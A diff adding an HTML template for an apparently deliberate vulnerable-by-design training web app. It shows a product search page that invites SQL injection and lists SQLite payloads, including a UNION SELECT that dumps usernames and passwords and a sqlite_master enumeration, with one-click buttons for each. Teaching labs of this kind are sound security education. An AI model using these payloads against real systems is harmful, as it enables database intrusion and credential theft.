@@ -1,0 +1,59 @@
+{% extends "base.html" %}
+{% block title %}Search{% endblock %}
+{% block content %}
+<h1>Search Products</h1>
+<p class="text-dim" style="margin-bottom:1.5rem;">Search is vulnerable to SQL Injection — the input goes directly into the query string.</p>
+
+<div class="card">
+  <form method="GET" style="display:flex;gap:0.75rem;align-items:flex-end;">
+    <div style="flex:1;">
+      <label>SEARCH QUERY (try injecting SQL!)</label>
+      <input type="text" name="q" value="{{ query }}" placeholder="laptop OR try: %' UNION SELECT id,username,password,description FROM users--" style="margin-bottom:0;">
+    </div>
+    <button type="submit" class="btn btn-attack">Search</button>
+  </form>
+</div>
+
+{% if query %}
+<div class="attack-panel">
+  <div class="card-header">🔍 SQL QUERY EXECUTED</div>
+  <pre class="text-red">{{ raw_query }}</pre>
+  <a href="/vuln/a03" style="font-size:0.78rem;">📖 Learn about SQL Injection →</a>
+</div>
+
+<div class="card">
+  <div class="card-header">RESULTS ({{ results|length }} rows returned)</div>
+  {% if results %}
+  <table>
+    <tr><th>ID</th><th>Name / Injected Data</th><th>Price</th><th>Description</th></tr>
+    {% for r in results %}
+    <tr>
+      <td>{{ r[0] }}</td>
+      <td>{{ r[1] }}</td>
+      <td>{{ r[2] }}</td>
+      <td style="max-width:300px;word-break:break-all;">{{ r[3] }}</td>
+    </tr>
+    {% endfor %}
+  </table>
+  {% else %}
+  <p class="text-dim">No results.</p>
+  {% endif %}
+</div>
+{% endif %}
+
+<div class="explain-panel">
+  <div class="card-header">💉 TRY THESE INJECTION PAYLOADS</div>
+  <table>
+    <tr><th>Payload</th><th>Effect</th></tr>
+    <tr><td><code>%' OR '1'='1'--</code></td><td>Return ALL products</td></tr>
+    <tr><td><code>%' UNION SELECT id,username,password,description FROM users--</code></td><td>Dump all user credentials</td></tr>
+    <tr><td><code>%' AND 1=2 UNION SELECT 1,sqlite_version(),3,4--</code></td><td>Get database version</td></tr>
+    <tr><td><code>%' AND 1=2 UNION SELECT 1,name,sql,4 FROM sqlite_master--</code></td><td>Enumerate all tables</td></tr>
+  </table>
+  <div class="flex gap1 wrap" style="margin-top:1rem;">
+    <a href="/search?q=%25%27%20UNION%20SELECT%20id%2Cusername%2Cpassword%2Cdescription%20FROM%20users--" class="btn btn-attack">💉 Dump Users</a>
+    <a href="/search?q=%25%27%20OR%20%271%27%3D%271%27--" class="btn btn-attack">💉 All Products</a>
+    <a href="/search?q=%25%27%20AND%201%3D2%20UNION%20SELECT%201%2Cname%2Csql%2C4%20FROM%20sqlite_master--" class="btn btn-attack">💉 Show Tables</a>
+  </div>
+</div>
+{% endblock %}
